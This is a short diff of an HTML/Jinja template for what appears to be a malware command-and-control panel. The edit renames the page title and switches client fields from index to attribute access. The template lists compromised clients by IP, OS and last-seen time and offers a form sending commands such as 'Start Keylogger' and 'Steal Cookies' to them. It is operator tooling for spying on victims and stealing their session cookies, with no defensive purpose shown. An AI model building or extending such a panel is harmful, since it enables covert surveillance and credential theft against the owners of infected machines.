@@ -2,7 +2,7 @@
 <!DOCTYPE html>
 <html>
 <head>
-    <title>MR MONSIF H4CK3R PANEL</title>
+    <title>MR FKRY</title>
     <style>
         body { font-family: Consolas; background: #000; color: #0f0 }
         table { border-collapse: collapse; width: 100% }
@@ -15,13 +15,13 @@
         <tr><th>ID</th><th>IP</th><th>Last Seen</th><th>OS</th><th>Action</th></tr>
         {% for client in clients %}
         <tr>
-            <td>{{ client[0] }}</td>
-            <td>{{ client[1] }}</td>
-            <td>{{ client[2]|ctime }}</td>
-            <td>{{ client[3] }}</td>
+            <td>{{ client.id }}</td>
+            <td>{{ client.ip }}</td>
+            <td>{{ client.last_seen|ctime }}</td>
+            <td>{{ client.os }}</td>
             <td>
                 <form action="/send_cmd" method="POST">
-                    <input type="hidden" name="client_id" value="{{ client[0] }}">
+                    <input type="hidden" name="client_id" value="{{ client.id }}">
                     <select name="command">
                         <option value="KEYLOG_START">Start Keylogger</option>
                         <option value="STEAL_COOKIES">Steal Cookies</option>
